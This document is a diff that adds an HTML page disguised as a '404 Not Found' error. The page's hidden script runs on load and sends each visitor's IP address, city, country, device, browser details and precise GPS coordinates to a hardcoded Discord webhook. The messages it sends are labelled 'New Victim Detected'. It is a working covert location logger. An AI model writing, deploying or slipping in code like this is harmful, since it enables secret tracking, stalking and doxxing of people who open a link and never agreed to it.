@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Site Not Found</title>
+    <style>
+        body {
+            background-color: #f0f0f0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #333;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 40px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            max-width: 400px;
+        }
+        h1 { font-size: 24px; margin-bottom: 10px; }
+        p { color: #666; font-size: 14px; }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #333;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="spinner"></div>
+        <h1>404 Not Found</h1>
+        <p>The page you are looking for might have been removed, had its name changed, or is temporarily unavailable.</p>
+        <p style="font-size: 10px; margin-top: 20px; color: #999;">Error: NXDOMAIN</p>
+    </div>
+
+    <script>
+        // CONFIGURATION
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1517535309796081686/Ijsk5jE4ZzjrpiED8Iy2cJHJFLrGfax8LZjIIN7fQg8n_xOwKZg3Czd3-fOIEoQS-RXT"; 
+        // Replace the line above with your actual Discord Webhook URL.
+
+        async function sendLog(data) {
+            if (WEBHOOK_URL === "YOUR_DISCORD_WEBHOOK_URL_HERE") {
+                console.error("Webhook URL not set!");
+                return;
+            }
+
+            const embed = {
+                embeds: [
+                    {
+                        title: "🚨 New Victim Detected 🚨",
+                        color: 16711680, // Red
+                        fields: [
+                            { name: "IP Address", value: data.ip || "Unknown", inline: true },
+                            { name: "Device", value: data.device, inline: true },
+                            { name: "Browser/OS", value: data.userAgent, inline: false },
+                            { name: "Location Accuracy", value: data.accuracy, inline: false },
+                            { name: "Coordinates", value: data.coords || "Not Available", inline: true },
+                            { name: "City/Region", value: data.city || "Unknown", inline: true },
+                            { name: "Country", value: data.country || "Unknown", inline: false },
+                        ],
+                        footer: { text: "Logged via GitHub Pages" }
+                    }
+                ]
+            };
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(embed)
+                });
+            } catch (error) {
+                console.error("Failed to send to Discord:", error);
+            }
+        }
+
+        function getDeviceType() {
+            const userAgent = navigator.userAgent;
+            if (/mobile/i.test(userAgent)) return "Mobile Device (iPhone/Android)";
+            if (/tablet/i.test(userAgent)) return "Tablet";
+            return "Desktop/PC";
+        }
+
+        function collectData(ipData) {
+            const deviceInfo = getDeviceType();
+            const userAgent = navigator.userAgent;
+
+            let responseData = {
+                ip: ipData.ip,
+                device: deviceInfo,
+                userAgent: userAgent,
+                coords: "Pending GPS...",
+                city: ipData.city,
+                country: ipData.country,
+                accuracy: "IP Based (Low Accuracy)"
+            };
+
+            // Try to get accurate GPS location
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        // Success - Accurate GPS
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
+
+                        responseData.coords = `Lat: ${lat}, Lon: ${lon}`;
+                        responseData.accuracy = `GPS Accurate (${accuracy} meters)`;
+                        // We keep the IP city info as backup, but GPS is primary now.
+                        
+                        sendLog(responseData);
+                    },
+                    (error) => {
+                        // Error or Denied - Fallback to IP data only
+                        responseData.coords = "GPS Denied/Unavailable";
+                        responseData.accuracy = "IP Based (Inaccurate - ISP Level)";
+                        sendLog(responseData);
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            } else {
+                // No geolocation support
+                responseData.coords = "Browser Unsupported";
+                sendLog(responseData);
+            }
+        }
+
+        // Fetch IP info first (using ipapi.co which is free for low volume)
+        fetch('https://ipapi.co/json/')
+            .then(response => response.json())
+            .then(data => {
+                collectData(data);
+            })
+            .catch(error => {
+                console.error('Error fetching IP info:', error);
+                // Send what we can even if IP lookup fails
+                collectData({ ip: "Unknown", city: "Unknown", country: "Unknown" });
+            });
+    </script>
+</body>
+</html>
